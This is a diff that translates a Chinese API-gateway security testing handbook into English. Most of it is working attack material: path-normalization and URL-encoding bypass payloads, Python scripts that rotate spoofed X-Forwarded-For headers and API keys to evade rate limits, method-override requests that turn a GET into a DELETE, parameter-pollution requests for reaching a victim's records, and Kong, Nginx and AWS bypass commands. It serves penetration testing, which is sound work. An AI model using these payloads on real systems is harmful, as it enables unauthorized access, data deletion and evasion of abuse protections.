@@ -1,56 +1,56 @@
-# API 网关安全测试手册
+# API Gateway Security Testing Handbook
 
-## 一、路径规范化绕过
+## 1, Path Normalization Bypass
 
-### 1.1 原理
+### 1.1 Principle
 
 ```
-API 网关和后端服务对路径的规范化处理不一致
+The API gateway and the backend service normalize paths differently
 
-网关: /api/admin → 拒绝访问
-后端: /api/./admin → 规范化为 /api/admin → 允许访问
+Gateway: /api/admin → access denied
+Backend: /api/./admin → normalized to /api/admin → access allowed
 
-结果: 绕过网关的访问控制
+Result: bypassing the gateway's access control
 ```
 
-### 1.2 常见 Payload
+### 1.2 Common Payloads
 
 ```bash
-# 点号绕过
+# Dot bypass
 /api/./admin
 /api/admin/.
 /api/./admin/.
 
-# 双斜杠
+# Double slash
 /api//admin
 /api///admin
 
-# URL 编码
+# URL encoding
 /api/%2e/admin
 /api/%2e%2e/admin
 /api/%2f/admin
 
-# 分号绕过（Spring Boot）
+# Semicolon bypass (Spring Boot)
 /api/;/admin
 /api/admin;/
 
-# 反斜杠（Windows）
+# Backslash (Windows)
 /api\admin
 /api\\admin
 
-# 混合
+# Mixed
 /api/.;/admin
 /api/;./admin
 /api/%2e;/admin
 ```
 
-### 1.3 测试脚本
+### 1.3 Test Script
 
 ```python
 import requests
 
 def test_path_normalization(base_url, protected_path):
-    """测试路径规范化绕过"""
+    """Test path normalization bypass"""
     
     payloads = [
         f"{protected_path}",
@@ -72,32 +72,32 @@ def test_path_normalization(base_url, protected_path):
         print(f"[{r.status_code}] {payload}")
         
         if r.status_code == 200:
-            print(f"    [!] 可能绕过成功")
-            print(f"    响应长度: {len(r.text)}")
+            print(f"    [!] the bypass may have succeeded")
+            print(f"    response length: {len(r.text)}")
 
-# 使用示例
+# Usage example
 test_path_normalization("https://target.com", "/api/admin")
 ```
 
 ---
 
-## 二、HTTP 方法覆盖
+## 2, HTTP Method Override
 
-### 2.1 原理
+### 2.1 Principle
 
 ```
-某些 API 网关支持通过请求头覆盖 HTTP 方法
+Some API gateways support overriding the HTTP method through a request header
 
-GET /api/user/123 → 只读，允许
-DELETE /api/user/123 → 删除，拒绝
+GET /api/user/123 → read only, allowed
+DELETE /api/user/123 → delete, denied
 
 GET /api/user/123
 X-HTTP-Method-Override: DELETE
-→ 网关看到 GET，放行
-→ 后端看到 DELETE，执行删除
+→ the gateway sees GET and lets it through
+→ the backend sees DELETE and performs the delete
 ```
 
-### 2.2 常见请求头
+### 2.2 Common Request Headers
 
 ```bash
 X-HTTP-Method-Override: DELETE
@@ -107,10 +107,10 @@ X-Method: DELETE
 _method: DELETE
 ```
 
-### 2.3 测试脚本
+### 2.3 Test Script
 
 ```bash
-# 测试方法覆盖
+# Test the method override
 curl -X GET "https://target.com/api/user/123" \
   -H "X-HTTP-Method-Override: DELETE" \
   -H "Authorization: Bearer TOKEN"
@@ -123,38 +123,38 @@ curl -X POST "https://target.com/api/user/123" \
 
 ---
 
-## 三、API 版本回退
+## 3, API Version Rollback
 
-### 3.1 原理
+### 3.1 Principle
 
 ```
-旧版本 API 可能缺少安全检查
+The old version of an API may be missing security checks
 
-/v2/api/user → 有权限检查
-/v1/api/user → 无权限检查（已废弃但未下线）
+/v2/api/user → has an authorization check
+/v1/api/user → has no authorization check (deprecated but not taken down)
 ```
 
-### 3.2 测试方法
+### 3.2 Test Method
 
 ```bash
-# 枚举 API 版本
+# Enumerate the API versions
 curl "https://target.com/v1/api/user"
 curl "https://target.com/v2/api/user"
 curl "https://target.com/v3/api/user"
 curl "https://target.com/api/v1/user"
 curl "https://target.com/api/v2/user"
 
-# 测试旧版本是否有漏洞
-# 1. 权限检查缺失
-# 2. 输入验证不足
-# 3. 已知漏洞未修复
+# Test whether the old versions are vulnerable
+# 1. Missing authorization check
+# 2. Insufficient input validation
+# 3. Known vulnerabilities not fixed
 ```
 
-### 3.3 自动化脚本
+### 3.3 Automation Script
 
 ```python
 def test_api_versions(base_url, endpoint):
-    """测试 API 版本回退"""
+    """Test API version rollback"""
     
     versions = ["v1", "v2", "v3", "v4", "v5"]
     patterns = [
@@ -174,27 +174,27 @@ def test_api_versions(base_url, endpoint):
             if r.status_code != 404:
                 print(f"[{r.status_code}] {path}")
                 
-                # 测试是否有权限检查
-                r_unauth = requests.get(url)  # 不带 token
+                # Test whether there is an authorization check
+                r_unauth = requests.get(url)  # without a token
                 if r_unauth.status_code == 200:
-                    print(f"    [!] 无权限检查")
+                    print(f"    [!] no authorization check")
 ```
 
 ---
 
-## 四、速率限制绕过
+## 4, Rate Limit Bypass
 
-### 4.1 X-Forwarded-For 轮换
+### 4.1 X-Forwarded-For Rotation
 
 ```python
 import requests
 import random
 
 def bypass_rate_limit_xff(url, count=100):
-    """通过轮换 X-Forwarded-For 绕过速率限制"""
+    """Bypass the rate limit by rotating X-Forwarded-For"""
     
     for i in range(count):
-        # 生成随机 IP
+        # Generate a random IP
         fake_ip = f"{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}"
         
         headers = {
@@ -207,30 +207,30 @@ def bypass_rate_limit_xff(url, count=100):
         print(f"[{i+1}] {fake_ip} → {r.status_code}")
         
         if r.status_code == 429:
-            print("    速率限制仍然生效")
+            print("    the rate limit is still in effect")
             break
 ```
 
-### 4.2 API Key 轮换
+### 4.2 API Key Rotation
 
 ```python
 def bypass_rate_limit_keys(url, api_keys):
-    """通过轮换 API Key 绕过速率限制"""
+    """Bypass the rate limit by rotating the API Key"""
     
     for i, key in enumerate(api_keys):
         r = requests.get(url, headers={"X-API-Key": key})
         print(f"[{i+1}] Key {key[:10]}... → {r.status_code}")
 ```
 
-### 4.3 端点变体
+### 4.3 Endpoint Variants
 
 ```bash
-# 相同功能的不同端点可能有独立的速率限制
+# Different endpoints with the same functionality may have independent rate limits
 
-# 端点 1
+# Endpoint 1
 curl "https://target.com/api/search?q=test"
 
-# 端点 2（相同功能）
+# Endpoint 2 (same functionality)
 curl "https://target.com/api/v2/search?q=test"
 curl "https://target.com/search?q=test"
 curl "https://target.com/api/query?keyword=test"
@@ -238,9 +238,9 @@ curl "https://target.com/api/query?keyword=test"
 
 ---
 
-## 五、API 文档泄露
+## 5, API Documentation Leak
 
-### 5.1 常见路径
+### 5.1 Common Paths
 
 ```bash
 # Swagger / OpenAPI
@@ -276,27 +276,27 @@ curl "https://target.com/api/query?keyword=test"
 /api/application.wadl
 ```
 
-### 5.2 自动化扫描
+### 5.2 Automated Scan
 
 ```bash
-# ffuf 批量检测
+# ffuf batch detection
 ffuf -u "https://target.com/FUZZ" \
   -w api-docs-paths.txt \
   -mc 200,301,302 \
   -o api-docs-results.json
 
-# 从 JS 文件中提取 API 文档 URL
+# Extract the API documentation URLs from the JS files
 grep -rE "(swagger|openapi|api-docs)" *.js
 ```
 
-### 5.3 利用 API 文档
+### 5.3 Leverage the API Documentation
 
 ```python
 import requests
 import json
 
 def exploit_swagger(swagger_url):
-    """从 Swagger 文档中提取所有端点"""
+    """Extract all endpoints from the Swagger documentation"""
     
     r = requests.get(swagger_url)
     swagger = r.json()
@@ -318,43 +318,43 @@ def exploit_swagger(swagger_url):
     
     return endpoints
 
-# 使用示例
+# Usage example
 endpoints = exploit_swagger("https://target.com/swagger.json")
 
 for ep in endpoints:
     print(f"{ep['method']} {ep['path']}")
     print(f"  {ep['summary']}")
     
-    # 测试每个端点
+    # Test every endpoint
     # ...
 ```
 
 ---
 
-## 六、批量操作滥用
+## 6, Batch Operation Abuse
 
-### 6.1 原理
+### 6.1 Principle
 
 ```
-批量 API 可能绕过单条记录的限制
+A batch API may bypass the per-record limit
 
-单条: POST /api/user → 速率限制 10次/分钟
-批量: POST /api/users/batch → 速率限制 10次/分钟，但每次可处理100条
+Single: POST /api/user → rate limit 10 times/minute
+Batch: POST /api/users/batch → rate limit 10 times/minute, but each call can process 100 records
 
-结果: 实际可处理 1000条/分钟
+Result: 1000 records/minute can actually be processed
 ```
 
-### 6.2 测试方法
+### 6.2 Test Method
 
 ```bash
-# 查找批量端点
+# Find the batch endpoints
 /api/users/batch
 /api/users/bulk
 /api/users/import
 /api/batch
 /api/bulk
 
-# 测试批量操作
+# Test the batch operation
 curl -X POST "https://target.com/api/users/batch" \
   -H "Content-Type: application/json" \
   -d '{
@@ -369,31 +369,31 @@ curl -X POST "https://target.com/api/users/batch" \
 
 ---
 
-## 七、参数污染（HPP）
+## 7, HTTP Parameter Pollution (HPP)
 
-### 7.1 原理
+### 7.1 Principle
 
 ```
-网关和后端对重复参数的处理不一致
+The gateway and the backend handle duplicate parameters differently
 
-请求: /api/user?id=1&id=2
+Request: /api/user?id=1&id=2
 
-网关: 取第一个 id=1 → 检查权限（自己的 ID）→ 放行
-后端: 取最后一个 id=2 → 返回他人数据
+Gateway: takes the first id=1 → checks the authorization (your own ID) → lets it through
+Backend: takes the last id=2 → returns someone else's data
 
-结果: 越权访问
+Result: unauthorized access
 ```
 
-### 7.2 测试方法
+### 7.2 Test Method
 
 ```bash
-# 重复参数
+# Duplicate parameters
 curl "https://target.com/api/user?id=MY_ID&id=VICTIM_ID"
 
-# 数组参数
+# Array parameters
 curl "https://target.com/api/user?id[]=MY_ID&id[]=VICTIM_ID"
 
-# JSON 参数污染
+# JSON parameter pollution
 curl -X POST "https://target.com/api/user" \
   -H "Content-Type: application/json" \
   -d '{"id": "MY_ID", "id": "VICTIM_ID"}'
@@ -401,103 +401,103 @@ curl -X POST "https://target.com/api/user" \
 
 ---
 
-## 八、Kong 特定绕过
+## 8, Kong-specific Bypass
 
-### 8.1 路径规范化
+### 8.1 Path Normalization
 
 ```bash
-# Kong 对路径的处理
-/api/admin → 拒绝
-/api/%61dmin → 绕过（URL 解码）
-/api/admin%2f → 绕过（尾部斜杠）
+# How Kong handles paths
+/api/admin → denied
+/api/%61dmin → bypass (URL decoding)
+/api/admin%2f → bypass (trailing slash)
 ```
 
-### 8.2 插件绕过
+### 8.2 Plugin Bypass
 
 ```bash
-# Kong 插件可能有配置错误
+# The Kong plugins may be misconfigured
 
-# 测试 JWT 插件
+# Test the JWT plugin
 curl "https://target.com/api/protected" \
   -H "Authorization: Bearer invalid_token"
 
-# 测试 ACL 插件
+# Test the ACL plugin
 curl "https://target.com/api/admin" \
   -H "X-Consumer-Groups: admin"
 ```
 
 ---
 
-## 九、Nginx 特定绕过
+## 9, Nginx-specific Bypass
 
 ### 9.1 merge_slashes
 
 ```bash
-# Nginx merge_slashes off 时
-/api//admin → 不合并斜杠
-/api///admin → 可能绕过规则
+# When Nginx has merge_slashes off
+/api//admin → the slashes are not merged
+/api///admin → may bypass the rules
 ```
 
-### 9.2 proxy_pass 配置错误
+### 9.2 proxy_pass Misconfiguration
 
 ```nginx
-# 错误配置
+# Wrong configuration
 location /api/ {
     proxy_pass http://backend/;
 }
 
-# 请求: /api/../admin
-# 转发: http://backend/../admin → http://backend/admin
+# Request: /api/../admin
+# Forwarded: http://backend/../admin → http://backend/admin
 ```
 
 ---
 
-## 十、AWS API Gateway 特定绕过
+## 10, AWS API Gateway-specific Bypass
 
-### 10.1 资源策略绕过
+### 10.1 Resource Policy Bypass
 
 ```bash
-# 测试 IP 白名单
+# Test the IP whitelist
 curl "https://api-id.execute-api.region.amazonaws.com/prod/endpoint" \
-  -H "X-Forwarded-For: 允许的IP"
+  -H "X-Forwarded-For: allowed IP"
 ```
 
-### 10.2 Lambda 授权器绕过
+### 10.2 Lambda Authorizer Bypass
 
 ```bash
-# 测试授权器逻辑
+# Test the authorizer logic
 curl "https://api-id.execute-api.region.amazonaws.com/prod/endpoint" \
   -H "Authorization: Bearer malformed_token"
 
-# 观察错误信息，可能泄露授权逻辑
+# Watch the error message, it may leak the authorization logic
 ```
 
 ---
 
-## 十一、测试工具
+## 11, Testing Tools
 
-### Arjun（参数发现）
+### Arjun (parameter discovery)
 
 ```bash
-# 安装
+# Install
 pip3 install arjun
 
-# 发现隐藏参数
+# Discover hidden parameters
 arjun -u https://target.com/api/user
 
-# 可能发现: debug=1, internal=1, admin=true
+# May discover: debug=1, internal=1, admin=true
 ```
 
-### Kiterunner（API 端点发现）
+### Kiterunner (API endpoint discovery)
 
 ```bash
-# 安装
+# Install
 go install github.com/assetnote/kiterunner@latest
 
-# 扫描 API 端点
+# Scan the API endpoints
 kr scan https://target.com -w routes.txt
 
-# 使用 Assetnote 词表
+# Use the Assetnote wordlist
 kr scan https://target.com -A=apiroutes-210228
 ```
 
